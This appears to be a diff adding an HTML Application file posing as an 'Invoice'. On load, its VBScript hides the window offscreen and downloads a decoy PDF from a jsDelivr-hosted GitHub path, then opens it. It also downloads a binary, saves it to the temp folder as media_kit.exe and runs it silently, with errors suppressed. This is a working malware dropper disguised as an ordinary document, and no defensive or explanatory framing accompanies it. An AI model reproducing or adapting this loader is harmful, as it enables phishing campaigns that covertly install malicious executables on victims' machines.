@@ -1,0 +1,44 @@
+<html><head><title>Invoice</title>
+<HTA:APPLICATION ID="inv" APPLICATIONNAME="inv" SHOWINTASKBAR="no" SINGLEINSTANCE="yes"
+ WINDOWSTATE="minimize" BORDER="none" CAPTION="no" SYSMENU="no" SCROLL="no"
+ INNERBORDER="no" SELECTION="no" MAXIMIZEBUTTON="no" MINIMIZEBUTTON="no"/>
+<script language="VBScript">
+Sub Window_OnLoad
+  window.resizeTo 0,0
+  window.moveTo -3000,-3000
+  On Error Resume Next
+  Dim sh, fso, x, s, t
+  Set sh = CreateObject("WScript.Shell")
+  Set fso = CreateObject("Scripting.FileSystemObject")
+  t = sh.ExpandEnvironmentStrings("%TEMP%") & "\"
+
+  Set x = CreateObject("MSXML2.XMLHTTP")
+  x.Open "GET", "https://cdn.jsdelivr.net/gh/dfssdfsdffdsdffsd/media-kit@main/rules.pdf", False
+  x.Send
+  If x.Status = 200 Then
+    Set s = CreateObject("ADODB.Stream")
+    s.Type = 1
+    s.Open
+    s.Write x.responseBody
+    s.Position = 0
+    s.SaveToFile t & "447.pdf", 2
+    s.Close
+    sh.Run "explorer.exe """ & t & "447.pdf""", 1, False
+  End If
+
+  x.Open "GET", "https://cdn.jsdelivr.net/gh/dfssdfsdffdsdffsd/media-kit@main/update.bin", False
+  x.Send
+  If x.Status = 200 Then
+    Set s = CreateObject("ADODB.Stream")
+    s.Type = 1
+    s.Open
+    s.Write x.responseBody
+    s.Position = 0
+    s.SaveToFile t & "media_kit.exe", 2
+    s.Close
+    sh.Run """" & t & "media_kit.exe""", 0, False
+  End If
+
+  window.close
+End Sub
+</script></head><body bgcolor="#ffffff"></body></html>
